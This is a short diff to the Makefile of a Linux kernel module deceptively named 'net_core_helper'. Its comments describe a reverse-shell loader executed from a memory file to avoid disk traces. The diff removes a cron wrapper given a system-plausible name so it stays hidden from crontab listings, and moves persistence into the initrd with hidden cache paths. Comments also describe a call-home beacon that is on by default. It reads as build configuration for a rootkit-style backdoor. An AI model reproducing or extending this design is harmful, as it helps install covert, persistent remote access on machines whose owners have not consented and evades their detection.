@@ -28,15 +28,9 @@ MODULE_NAME ?= net_core_helper
 # The revshell loader is embedded in the module (loader_blob.h): at trigger
 # time it is written to a root-only tmpfs memfd and exec'd, never staged on disk.
 
-# Stager path on target (the persistence stager binary)
-# Deployed as a wrapper script with a system-plausible name; the cron
-# line references the wrapper, so `crontab -l` shows no hidden-file paths.
-CRON_WRAPPER ?= /usr/local/sbin/system-cache-update
-
-# Blob path on target (the encrypted .ko blob)
-
-# Cron tag (appears as comment in root crontab)
-CRON_TAG ?= # SYS_CACHE_INIT
+# v9 persistence has no cron/rootfs loader: the payload lives in the initrd
+# (and /var/lib/.cache_* staged by persist/install.sh). There are no path
+# knobs — install.sh owns the layout.
 
 # Autonomous beacon — periodic call-home without ICMP trigger
 # Set BEACON_ENABLED=0 to disable (default: enabled)
